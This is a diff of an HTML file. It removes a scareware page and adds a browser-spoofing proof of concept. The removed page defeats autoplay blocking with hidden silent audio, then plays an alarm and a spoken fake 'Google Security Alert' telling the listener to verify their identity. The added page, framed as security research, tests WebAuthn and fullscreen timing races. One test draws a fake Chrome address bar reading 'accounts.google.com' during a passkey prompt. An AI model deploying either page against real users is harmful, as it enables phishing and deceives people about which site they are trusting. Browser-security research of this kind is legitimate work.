@@ -1,212 +1,278 @@
- <!DOCTYPE html>
-  <html lang="en">
-  <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Security Alert</title>
-  <style>
-    * { margin: 0; padding: 0; box-sizing: border-box; }
-    body { background: #fff; min-height: 100vh; }
-    iframe, audio, video, embed, object { display: none; }
-  </style>
-  </head>
-  <body>
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>WebAuthn + Fullscreen Timing PoC</title>
+<style>
+* { margin: 0; padding: 0; box-sizing: border-box; }
+body { font-family: system-ui; background: #111; color: #eee; padding: 20px; }
+h1 { font-size: 18px; margin-bottom: 10px; }
+.info { font-size: 13px; color: #aaa; margin-bottom: 20px; }
+button { padding: 12px 24px; font-size: 15px; border: none; border-radius: 6px; cursor: pointer; margin: 6px; }
+.btn-test { background: #c0392b; color: #fff; }
+.btn-test:hover { background: #e74c3c; }
+.btn-info { background: #2c3e50; color: #fff; }
+#log { background: #1a1a2e; border: 1px solid #333; border-radius: 6px; padding: 12px; margin-top: 16px; font-family: monospace; font-size: 12px; max-height: 400px; overflow-y: auto; white-s
+pace: pre-wrap; }
+.fake-bar { display: none; position: fixed; top: 0; left: 0; right: 0; height: 56px; background: #202124; z-index: 999999; align-items: center; padding: 0 12px; border-bottom: 1px solid #3c4
+043; }
+.fake-bar .url-box { flex: 1; background: #303134; border-radius: 24px; padding: 8px 16px; margin: 0 8px; color: #8ab4f8; font-size: 14px; font-family: system-ui; display: flex; align-items:
+ center; }
+.fake-bar .lock { color: #81c995; margin-right: 8px; }
+.fake-bar .nav-btn { color: #9aa0a6; font-size: 20px; padding: 8px; cursor: default; }
+.section { background: #1e1e2e; border-radius: 8px; padding: 16px; margin-bottom: 16px; }
+h2 { font-size: 15px; color: #f39c12; margin-bottom: 8px; }
+</style>
+</head>
+<body>
 
-  <iframe src="data:text/html,<script>var a=new Audio();a.src='data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=';a.loop=true;a.volume=0.001;a.play();</script>" allow="autoplay" style="display:none"></iframe>
+<h1>WebAuthn + Fullscreen Timing Race PoC</h1>
+<p class="info">Tests whether fullscreen can be entered while a WebAuthn prompt is active, or immediately after.<br>
+Run on localhost or researcher-owned domain. Test across platforms.</p>
 
-  <iframe src="data:text/html,<script>var c=new (AudioContext||webkitAudioContext)();var o=c.createOscillator();o.frequency.value=40;o.type='sine';var g=c.createGain();g.gain.value=0.001;o.connect(g);g.connect(c.destination);o.start();</script>" allow="autoplay" style="display:none"></iframe>
+<div class="section">
+<h2>Test A: Fullscreen THEN WebAuthn</h2>
+<p class="info">Enter fullscreen first, then trigger passkey prompt. Does the prompt show correct origin context?</p>
+<button class="btn-test" onclick="testA()">Run Test A</button>
+</div>
 
-  <iframe src="data:text/html,<embed src='data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=' autostart=true volume=0 loop=true style=display:none>" allow="autoplay" style="display:none"></iframe>
+<div class="section">
+<h2>Test B: WebAuthn THEN Fullscreen (timing race)</h2>
+<p class="info">Trigger WebAuthn, then immediately request fullscreen. Does fullscreen activate while prompt is showing?</p>
+<button class="btn-test" onclick="testB()">Run Test B</button>
+</div>
 
-  <audio id="silent1" preload="auto" loop style="display:none">
-    <source src="data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=" type="audio/wav">
-  </audio>
+<div class="section">
+<h2>Test C: WebAuthn + Delayed Fullscreen (various delays)</h2>
+<p class="info">Trigger WebAuthn, wait N ms, then request fullscreen.</p>
+<button class="btn-test" onclick="testC(0)">0ms</button>
+<button class="btn-test" onclick="testC(50)">50ms</button>
+<button class="btn-test" onclick="testC(100)">100ms</button>
+<button class="btn-test" onclick="testC(200)">200ms</button>
+<button class="btn-test" onclick="testC(500)">500ms</button>
+<button class="btn-test" onclick="testC(1000)">1000ms</button>
+</div>
 
-  <audio id="silent2" preload="auto" loop style="display:none">
-    <source src="data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=" type="audio/wav">
-  </audio>
+<div class="section">
+<h2>Test D: Fullscreen with fake address bar + WebAuthn</h2>
+<p class="info">Full chain: enter fullscreen, draw fake bar showing "accounts.google.com", then trigger WebAuthn.</p>
+<button class="btn-test" onclick="testD()">Run Test D</button>
+</div>
 
-  <audio id="silent3" preload="auto" loop style="display:none">
-    <source src="data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=" type="audio/wav">
-  </audio>
+<div class="section">
+<h2>Test E: Post-dismiss fullscreen (gesture reuse)</h2>
+<p class="info">After user dismisses WebAuthn prompt, does that count as a user gesture for fullscreen?</p>
+<button class="btn-test" onclick="testE()">Run Test E</button>
+</div>
 
-  <script>
-  (function() {
-    var unlocked = false;
-    var played = false;
+<div class="section">
+<button class="btn-info" onclick="exitFS()">Exit Fullscreen</button>
+<button class="btn-info" onclick="clearLog()">Clear Log</button>
+<button class="btn-info" onclick="detectPlatform()">Detect Platform</button>
+</div>
 
-    function raceUnlock() {
-      try {
-        var ctx1 = new (window.AudioContext || window.webkitAudioContext)();
-        var osc1 = ctx1.createOscillator();
-        osc1.frequency.value = 30;
-        var g1 = ctx1.createGain();
-        g1.gain.value = 0.001;
-        osc1.connect(g1);
-        g1.connect(ctx1.destination);
-        osc1.start();
-        if (ctx1.state === 'running') unlocked = true;
-        if (ctx1.state === 'suspended') ctx1.resume().then(function(){unlocked=true;});
-      } catch(e) {}
+<div id="log"></div>
 
-      try {
-        var a1 = document.getElementById('silent1');
-        a1.volume = 0.001;
-        a1.play().then(function(){unlocked=true;}).catch(function(){});
-      } catch(e) {}
+<div class="fake-bar" id="fakeBar">
+  <span class="nav-btn">←</span>
+  <span class="nav-btn">→</span>
+  <div class="url-box">
+    <span class="lock">🔒</span>
+    <span>accounts.google.com/signin/v2/challenge/passkey</span>
+  </div>
+  <span class="nav-btn">⋮</span>
+</div>
 
-      try {
-        var a2 = document.getElementById('silent2');
-        a2.volume = 0.001;
-        a2.play().then(function(){unlocked=true;}).catch(function(){});
-      } catch(e) {}
+<script>
+const logEl = document.getElementById('log');
+const fakeBar = document.getElementById('fakeBar');
 
-      try {
-        var a3 = document.getElementById('silent3');
-        a3.volume = 0.001;
-        a3.play().then(function(){unlocked=true;}).catch(function(){});
-      } catch(e) {}
+function log(msg) {
+  const ts = new Date().toISOString().substr(11, 12);
+  logEl.textContent += `[${ts}] ${msg}\n`;
+  logEl.scrollTop = logEl.scrollHeight;
+}
 
-      for (var i = 0; i < 5; i++) {
-        try {
-          var sa = new Audio('data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA=');
-          sa.volume = 0.001;
-          sa.play().then(function(){unlocked=true;}).catch(function(){});
-        } catch(e) {}
-      }
+function clearLog() { logEl.textContent = ''; }
 
-      for (var j = 0; j < 3; j++) {
-        try {
-          var ctxn = new (window.AudioContext || window.webkitAudioContext)();
-          var oscn = ctxn.createOscillator();
-          oscn.frequency.value = 20 + j * 10;
-          var gn = ctxn.createGain();
-          gn.gain.value = 0.001;
-          oscn.connect(gn);
-          gn.connect(ctxn.destination);
-          oscn.start();
-          if (ctxn.state === 'running') unlocked = true;
-          if (ctxn.state === 'suspended') ctxn.resume().then(function(){unlocked=true;});
-        } catch(e) {}
-      }
-    }
+function exitFS() {
+  if (document.fullscreenElement) document.exitFullscreen();
+  fakeBar.style.display = 'none';
+}
 
-    function playMainAudio() {
-      if (played) return;
-      played = true;
+function detectPlatform() {
+  log(`UA: ${navigator.userAgent}`);
+  log(`Platform: ${navigator.platform}`);
+  log(`Touch: ${navigator.maxTouchPoints}`);
+  log(`Screen: ${screen.width}x${screen.height}`);
+  log(`Fullscreen supported: ${document.fullscreenEnabled}`);
+  log(`WebAuthn supported: ${'credentials' in navigator}`);
+}
 
-      try {
-        var ctx = new (window.AudioContext || window.webkitAudioContext)();
-        var sr = ctx.sampleRate;
-        var dur = 3.5;
-        var buf = ctx.createBuffer(1, sr * dur, sr);
-        var d = buf.getChannelData(0);
+function isFullscreen() {
+  return !!document.fullscreenElement;
+}
 
-        for (var i = 0; i < d.length; i++) {
-          var t = i / sr;
-          var freq = 880 + (Math.floor(t * 4) % 2) * 440 + Math.floor(t * 2) % 2 * 220;
-          var env = Math.max(0, 1 - (t / dur));
-          var pulse = (Math.sin(2 * Math.PI * 6 * t) > 0) ? 1 : 0.3;
-          d[i] = Math.sin(2 * Math.PI * freq * t) * 0.35 * env * pulse;
-        }
+function enterFullscreen() {
+  return document.documentElement.requestFullscreen().then(() => {
+    log(`✓ Fullscreen ENTERED (element: ${document.fullscreenElement?.tagName})`);
+    return true;
+  }).catch(e => {
+    log(`✗ Fullscreen DENIED: ${e.message}`);
+    return false;
+  });
+}
 
-        var src = ctx.createBufferSource();
-        src.buffer = buf;
+function monitorFullscreen() {
+  document.addEventListener('fullscreenchange', () => {
+    log(`[event] fullscreenchange → ${isFullscreen() ? 'IN fullscreen' : 'EXITED fullscreen'}`);
+  });
+}
+monitorFullscreen();
 
-        var filter = ctx.createBiquadFilter();
-        filter.type = 'bandpass';
-        filter.frequency.value = 1000;
-        filter.Q.value = 1.5;
-
-        var gain = ctx.createGain();
-        gain.gain.value = 0.7;
-
-        src.connect(filter);
-        filter.connect(gain);
-        gain.connect(ctx.destination);
-        src.start();
-
-        src.onended = function() {
-          startTTS();
-        };
-
-        setTimeout(startTTS, 4000);
-
-      } catch(e) {
-        startTTS();
-      }
-    }
-
-    function startTTS() {
-      if (window.ttsDone) return;
-      window.ttsDone = true;
-
-      if (!('speechSynthesis' in window)) return;
-
-      var text = "Google Security Alert. Your account has been accessed from an unknown device. If this was not you, verify your identity immediately. This is an automated security message from Google.";
-
-      speechSynthesis.cancel();
-
-      for (var k = 0; k < 3; k++) {
-        try {
-          var u = new SpeechSynthesisUtterance(text);
-          u.lang = 'en-US';
-          u.rate = 0.8;
-          u.pitch = 1.0;
-          u.volume = 1.0;
-
-          var voices = speechSynthesis.getVoices();
-          var ev = voices.find(function(v){return v.lang.startsWith('en');});
-          if (ev) u.voice = ev;
-
-          speechSynthesis.speak(u);
-        } catch(e) {}
+// Fake WebAuthn challenge for testing
+function makeCredentialOptions() {
+  const challenge = new Uint8Array(32);
+  crypto.getRandomValues(challenge);
+  return {
+    publicKey: {
+      challenge: challenge,
+      rp: { name: "Test RP", id: location.hostname },
+      user: {
+        id: new Uint8Array(16),
+        name: "testuser@test.com",
+        displayName: "Test User"
+      },
+      pubKeyCredParams: [
+        { alg: -7, type: "public-key" },
+        { alg: -257, type: "public-key" }
+      ],
+      timeout: 30000,
+      authenticatorSelection: {
+        authenticatorAttachment: "platform",
+        userVerification: "preferred"
       }
     }
+  };
+}
 
-    raceUnlock();
-    setTimeout(raceUnlock, 50);
-    setTimeout(raceUnlock, 150);
-
-    setTimeout(function() {
-      for (var i = 0; i < 3; i++) {
-        try {
-          var ctx = new (window.AudioContext || window.webkitAudioContext)();
-          if (ctx.state === 'suspended') ctx.resume();
-        } catch(e) {}
-      }
-      playMainAudio();
-    }, 200);
-
-    setTimeout(function() {
-      if (!played) playMainAudio();
-    }, 500);
-
-    setTimeout(function() {
-      if (!played) {
-        try {
-          var ctx = new (window.AudioContext || window.webkitAudioContext)();
-          ctx.resume().then(function() { playMainAudio(); });
-        } catch(e) {
-          playMainAudio();
-        }
-      }
-    }, 1000);
-
-    document.addEventListener('visibilitychange', function() {
-      if (!document.hidden && !played) {
-        setTimeout(playMainAudio, 50);
-      }
-    });
-
-    if ('speechSynthesis' in window) {
-      speechSynthesis.getVoices();
-      speechSynthesis.onvoiceschanged = function() {
-        speechSynthesis.getVoices();
-      };
+function makeGetOptions() {
+  const challenge = new Uint8Array(32);
+  crypto.getRandomValues(challenge);
+  return {
+    publicKey: {
+      challenge: challenge,
+      rpId: location.hostname,
+      timeout: 30000,
+      userVerification: "preferred"
     }
-  })();
-  </script>
+  };
+}
 
-  </body>
-  </html>
+function triggerWebAuthn(mode) {
+  log(`→ Triggering WebAuthn ${mode}...`);
+  const opts = mode === 'create' ? makeCredentialOptions() : makeGetOptions();
+  const p = mode === 'create'
+    ? navigator.credentials.create(opts)
+    : navigator.credentials.get(opts);
+
+  return p.then(cred => {
+    log(`✓ WebAuthn ${mode} SUCCESS (id: ${cred?.id?.substring(0,16)}...)`);
+    return { success: true, credential: cred };
+  }).catch(e => {
+    log(`✗ WebAuthn ${mode} FAILED/CANCELLED: ${e.name}: ${e.message}`);
+    return { success: false, error: e };
+  });
+}
+
+// === TEST A: Fullscreen first, then WebAuthn ===
+async function testA() {
+  log('\n=== TEST A: Fullscreen → WebAuthn ===');
+  const fs = await enterFullscreen();
+  if (!fs) return;
+  log('Fullscreen active. Triggering WebAuthn in 500ms...');
+  setTimeout(async () => {
+    log(`Before WebAuthn: fullscreen=${isFullscreen()}`);
+    const result = await triggerWebAuthn('get');
+    log(`After WebAuthn: fullscreen=${isFullscreen()}`);
+    if (isFullscreen()) {
+      log('⚠ INTERESTING: Still in fullscreen after WebAuthn prompt!');
+    } else {
+      log('Browser exited fullscreen for WebAuthn prompt (expected on some platforms)');
+    }
+  }, 500);
+}
+
+// === TEST B: WebAuthn then immediate fullscreen ===
+async function testB() {
+  log('\n=== TEST B: WebAuthn → Immediate Fullscreen ===');
+  const webauthnPromise = triggerWebAuthn('get');
+  log('WebAuthn triggered. Requesting fullscreen immediately...');
+  const fsResult = await enterFullscreen().catch(e => {
+    log(`Fullscreen request during WebAuthn: ${e}`);
+    return false;
+  });
+  log(`Fullscreen result while WebAuthn pending: ${fsResult}`);
+  const result = await webauthnPromise;
+  log(`Final state: fullscreen=${isFullscreen()}`);
+}
+
+// === TEST C: WebAuthn + delayed fullscreen ===
+async function testC(delayMs) {
+  log(`\n=== TEST C: WebAuthn → Fullscreen after ${delayMs}ms ===`);
+  const webauthnPromise = triggerWebAuthn('get');
+  setTimeout(async () => {
+    log(`[+${delayMs}ms] Requesting fullscreen...`);
+    try {
+      await document.documentElement.requestFullscreen();
+      log(`[+${delayMs}ms] ⚠ Fullscreen ENTERED while WebAuthn pending!`);
+      log(`[+${delayMs}ms] fullscreen=${isFullscreen()}`);
+    } catch(e) {
+      log(`[+${delayMs}ms] Fullscreen denied: ${e.message}`);
+    }
+  }, delayMs);
+  const result = await webauthnPromise;
+  log(`WebAuthn done. fullscreen=${isFullscreen()}`);
+}
+
+// === TEST D: Full chain with fake address bar ===
+async function testD() {
+  log('\n=== TEST D: Fullscreen + Fake Bar + WebAuthn ===');
+  const fs = await enterFullscreen();
+  if (!fs) return;
+  fakeBar.style.display = 'flex';
+  log('Fake address bar shown (accounts.google.com)');
+  log('User sees: fullscreen + fake Chrome UI + "accounts.google.com"');
+  log('Triggering WebAuthn in 1s...');
+  setTimeout(async () => {
+    log(`Before WebAuthn: fullscreen=${isFullscreen()}`);
+    const result = await triggerWebAuthn('get');
+    log(`After WebAuthn: fullscreen=${isFullscreen()}, fakeBar=${fakeBar.style.display}`);
+    if (isFullscreen()) {
+      log('⚠ CRITICAL: Fullscreen + fake bar persisted through WebAuthn!');
+      log('User saw passkey prompt with fake "accounts.google.com" address bar');
+    }
+  }, 1000);
+}
+
+// === TEST E: Post-dismiss gesture reuse ===
+async function testE() {
+  log('\n=== TEST E: WebAuthn dismiss → Fullscreen (gesture reuse) ===');
+  log('Triggering WebAuthn. Cancel/dismiss the prompt, then watch for fullscreen...');
+  const result = await triggerWebAuthn('get');
+  log('WebAuthn prompt dismissed. Attempting fullscreen immediately...');
+  try {
+    await document.documentElement.requestFullscreen();
+    log('⚠ Fullscreen ENTERED after WebAuthn dismiss (gesture reused!)');
+  } catch(e) {
+    log(`Fullscreen denied after dismiss: ${e.message}`);
+  }
+}
+
+log('PoC loaded. Click a test to begin.');
+log('Tip: test on multiple platforms (Desktop, Android, ChromeOS)');
+detectPlatform();
+</script>
+</body>
+</html>
